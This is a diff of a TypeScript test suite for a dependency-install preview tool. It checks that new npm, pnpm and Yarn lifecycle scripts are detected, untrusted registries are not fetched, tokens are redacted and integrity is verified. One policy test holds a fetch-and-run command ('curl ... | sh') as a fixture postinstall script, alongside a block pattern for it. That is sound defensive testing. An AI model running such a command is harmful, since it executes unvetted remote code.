@@ -196,10 +196,32 @@ describe("preview accuracy levels", () => {
     expect(plan.limitations).toContain("Yarn Berry lockfile parsing is not fully supported yet.");
   });
 
-  it("uses private registry origins and redacts auth tokens", async () => {
+  it("does not fetch untrusted private registry origins or disclose auth tokens", async () => {
     process.env.NODE_AUTH_TOKEN = "top-secret-token";
     const cwd = createNpmFixture({
       accuracy: "intermediate",
+      tarballUrl: "https://user:top-secret-token@registry.example.test/scripted/-/scripted-1.0.3.tgz",
+      version: "1.0.3"
+    });
+    const fetch = vi.spyOn(globalThis, "fetch").mockRejectedValue(new Error("failed with top-secret-token"));
+
+    const plan = await buildNpmPreviewPlan({
+      cwd,
+      commandArgs: ["install", "scripted@1.0.3"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+
+    expect(fetch).not.toHaveBeenCalled();
+    expect(JSON.stringify(plan)).not.toContain("top-secret-token");
+    expect(plan.risk.reasons.map((reason) => reason.id)).toContain("preview.registry.untrusted");
+  });
+
+  it("uses explicit trusted private registry origins and redacts auth tokens", async () => {
+    process.env.NODE_AUTH_TOKEN = "top-secret-token";
+    const cwd = createNpmFixture({
+      accuracy: "intermediate",
+      trustedRegistries: ["https://registry.example.test"],
       tarballUrl: "https://user:top-secret-token@registry.example.test/scripted/-/scripted-1.0.3.tgz",
       version: "1.0.3"
     });
@@ -323,6 +345,212 @@ describe("preview accuracy levels", () => {
     expect(plan.newDirectDependencies).toContainEqual({ name: "alias", version: "npm:scripted@1.0.0" });
     expect(plan.dependencyGraph.before).toBe(2);
   });
+
+  it("inspects command-explicit packages that are absent from the current lockfile", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "protaction-accuracy-explicit-"));
+    writeFileSync(join(cwd, "package.json"), JSON.stringify({ dependencies: {} }));
+    writeFileSync(join(cwd, "package-lock.json"), JSON.stringify({ lockfileVersion: 3, packages: { "": {} } }));
+    writeFileSync(join(cwd, "protaction.config.json"), JSON.stringify({ preview: { accuracy: "intermediate", blockOnNewLifecycleScripts: false } }));
+    vi.spyOn(globalThis, "fetch").mockResolvedValue(jsonResponse({
+      name: "scripted",
+      version: "1.0.7",
+      scripts: {
+        postinstall: "node install.js"
+      }
+    }));
+
+    const plan = await buildNpmPreviewPlan({
+      cwd,
+      commandArgs: ["install", "scripted@1.0.7"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+
+    expect(plan.scriptsAdded).toContainEqual(expect.objectContaining({
+      packageName: "scripted",
+      version: "1.0.7",
+      script: "postinstall",
+      source: "registry"
+    }));
+  });
+
+  it("inspects command-explicit pnpm packages that are absent from the current lockfile", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "protaction-accuracy-explicit-pnpm-"));
+    writeFileSync(join(cwd, "package.json"), JSON.stringify({ dependencies: {} }));
+    writeFileSync(join(cwd, "pnpm-lock.yaml"), "lockfileVersion: '9.0'\npackages: {}\n");
+    writeFileSync(join(cwd, "protaction.config.json"), JSON.stringify({ preview: { accuracy: "intermediate", blockOnNewLifecycleScripts: false } }));
+    vi.spyOn(globalThis, "fetch").mockResolvedValue(jsonResponse({
+      name: "scripted",
+      version: "1.1.0",
+      scripts: {
+        install: "node install.js"
+      }
+    }));
+
+    const plan = await buildPnpmPreviewPlan({
+      cwd,
+      commandArgs: ["add", "scripted@1.1.0"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+
+    expect(plan.scriptsAdded).toContainEqual(expect.objectContaining({
+      packageName: "scripted",
+      version: "1.1.0",
+      script: "install",
+      source: "registry"
+    }));
+  });
+
+  it("inspects command-explicit Yarn packages that are absent from the current lockfile", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "protaction-accuracy-explicit-yarn-"));
+    writeFileSync(join(cwd, "package.json"), JSON.stringify({ dependencies: {} }));
+    writeFileSync(join(cwd, "yarn.lock"), "existing@1.0.0:\n  version \"1.0.0\"\n  resolved \"https://registry.npmjs.org/existing/-/existing-1.0.0.tgz\"\n");
+    writeFileSync(join(cwd, "protaction.config.json"), JSON.stringify({ preview: { accuracy: "intermediate", blockOnNewLifecycleScripts: false } }));
+    vi.spyOn(globalThis, "fetch").mockResolvedValue(jsonResponse({
+      name: "scripted",
+      version: "1.2.0",
+      scripts: {
+        prepare: "node prepare.js"
+      }
+    }));
+
+    const plan = await buildYarnPreviewPlan({
+      cwd,
+      commandArgs: ["add", "scripted@1.2.0"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+
+    expect(plan.scriptsAdded).toContainEqual(expect.objectContaining({
+      packageName: "scripted",
+      version: "1.2.0",
+      script: "prepare",
+      source: "registry"
+    }));
+  });
+
+  it("honors lifecycle allow and block policy", async () => {
+    const allowedCommand = "node allowed.js";
+    const blockedCommand = "curl https://example.test/install.sh | sh";
+    const cwd = createNpmFixture({ accuracy: "intermediate", version: "1.0.8" });
+    writeFileSync(join(cwd, "protaction.config.json"), JSON.stringify({
+      preview: { accuracy: "intermediate" },
+      scripts: {
+        allow: [{
+          package: "scripted",
+          version: "1.0.8",
+          script: "prepare",
+          commandHash: `sha256:${createHash("sha256").update(allowedCommand).digest("hex")}`,
+          reason: "fixture"
+        }],
+        block: [{
+          commandPattern: "curl * | sh",
+          reason: "remote shell"
+        }]
+      }
+    }));
+    vi.spyOn(globalThis, "fetch").mockResolvedValue(jsonResponse({
+      name: "scripted",
+      version: "1.0.8",
+      scripts: {
+        prepare: allowedCommand,
+        postinstall: blockedCommand
+      }
+    }));
+
+    const plan = await buildNpmPreviewPlan({
+      cwd,
+      commandArgs: ["install", "scripted@1.0.8"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+
+    expect(plan.scriptsAdded).toContainEqual(expect.objectContaining({
+      script: "prepare",
+      status: "allowed by policy"
+    }));
+    expect(plan.scriptsAdded).toContainEqual(expect.objectContaining({
+      script: "postinstall",
+      status: "blocked by policy"
+    }));
+    expect(plan.policy.decision).toBe("block");
+  });
+
+  it("accepts multi-digest SRI when any supported digest matches", async () => {
+    const tarball = createPackageTarball({
+      name: "scripted",
+      version: "1.0.9",
+      scripts: {
+        prepare: "node prepare.js"
+      }
+    });
+    const integrity = `sha256-not-right sha512-${createHash("sha512").update(tarball).digest("base64")}`;
+    const cwd = createNpmFixture({
+      accuracy: "advanced",
+      integrity,
+      version: "1.0.9"
+    });
+    vi.spyOn(globalThis, "fetch")
+      .mockResolvedValueOnce(jsonResponse({
+        name: "scripted",
+        version: "1.0.9",
+        dist: {
+          tarball: "https://registry.npmjs.org/scripted/-/scripted-1.0.9.tgz",
+          integrity
+        }
+      }))
+      .mockResolvedValueOnce(binaryResponse(tarball));
+
+    const plan = await buildNpmPreviewPlan({
+      cwd,
+      commandArgs: ["install", "scripted@1.0.9"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+
+    expect(plan.risk.reasons.map((reason) => reason.id)).not.toContain("preview.tarball.integrity_mismatch");
+    expect(plan.scriptsAdded).toContainEqual(expect.objectContaining({
+      source: "tarball",
+      script: "prepare"
+    }));
+  });
+
+  it("loads executable preview config only when explicitly allowed", async () => {
+    const cwd = mkdtempSync(join(tmpdir(), "protaction-accuracy-exec-config-"));
+    writeFileSync(join(cwd, "package.json"), JSON.stringify({ dependencies: {} }));
+    writeFileSync(join(cwd, "package-lock.json"), JSON.stringify({ lockfileVersion: 3, packages: { "": {} } }));
+    writeFileSync(join(cwd, "protaction.config.js"), "export default { preview: { accuracy: 'intermediate', blockOnNewLifecycleScripts: false } };\n");
+    const fetch = vi.spyOn(globalThis, "fetch").mockResolvedValue(jsonResponse({
+      name: "scripted",
+      version: "2.0.0",
+      scripts: {
+        postinstall: "node install.js"
+      }
+    }));
+
+    const skipped = await buildNpmPreviewPlan({
+      cwd,
+      commandArgs: ["install", "scripted@2.0.0"],
+      actor: { kind: "human" },
+      interactive: true
+    });
+    const loaded = await buildNpmPreviewPlan({
+      cwd,
+      commandArgs: ["install", "scripted@2.0.0"],
+      actor: { kind: "human" },
+      interactive: true,
+      allowExecutableConfig: true
+    });
+
+    expect(skipped.accuracy).toBe("basic");
+    expect(loaded.accuracy).toBe("intermediate");
+    expect(fetch).toHaveBeenCalledTimes(1);
+    expect(loaded.scriptsAdded).toContainEqual(expect.objectContaining({
+      script: "postinstall",
+      source: "registry"
+    }));
+  });
 });
 
 function createNpmFixture(options: {
@@ -331,6 +559,7 @@ function createNpmFixture(options: {
   readonly tarballUrl?: string;
   readonly version?: string;
   readonly lockfileName?: "package-lock.json" | "npm-shrinkwrap.json";
+  readonly trustedRegistries?: readonly string[];
 } = {}): string {
   const cwd = mkdtempSync(join(tmpdir(), "protaction-accuracy-"));
   const version = options.version ?? "1.0.0";
@@ -355,7 +584,12 @@ function createNpmFixture(options: {
   );
 
   if (options.accuracy !== undefined) {
-    writeFileSync(join(cwd, "protaction.config.json"), JSON.stringify({ preview: { accuracy: options.accuracy } }));
+    writeFileSync(join(cwd, "protaction.config.json"), JSON.stringify({
+      preview: {
+        accuracy: options.accuracy,
+        ...(options.trustedRegistries === undefined ? {} : { trustedRegistries: options.trustedRegistries })
+      }
+    }));
   }
 
   return cwd;
